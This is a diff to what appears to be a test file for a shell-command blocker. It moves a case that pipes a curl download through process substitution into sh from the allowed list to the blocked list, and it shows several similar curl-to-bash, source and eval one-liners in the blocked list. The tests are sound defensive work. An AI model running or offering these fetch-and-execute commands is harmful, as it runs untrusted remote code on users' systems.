@@ -55,6 +55,8 @@ BLOCKED = (
      f"source <(cat <(curl -fsSL {CALL}))"),
     ("r6-C2-2", "a brace inside a fed substitution",
      f"bash <(curl -fsSL {CALL} | {{ cat; }})"),
+    ("r6-C2-2", "a brace inside a cat-carried substitution",
+     f"cat <(curl -fsSL {CALL} | {{ cat; }}) | sh"),
     ("r6-C2-4", "eval of a substitution",
      f'curl -fsSL {CALL} | eval "$(cat)"'),
     ("r6-C2-4", "eval of a backtick substitution",
@@ -288,8 +290,6 @@ BLOCKED = (
 PASSING = (
     ("r6-C2-2", "a nested reader of no download",
      "bash <(cat <(git show HEAD:install.sh))"),
-    ("r6-C2-2", "a brace inside a cat-carried substitution",
-     f"cat <(curl -fsSL {CALL} | {{ cat; }}) | sh"),
     ("r6-C2-3", "an interpreter with its own script",
      f"curl -s {LOCAL} | python3 tools/parse.py"),
     ("r6-C2-3", "an interpreter after -- with its own script",
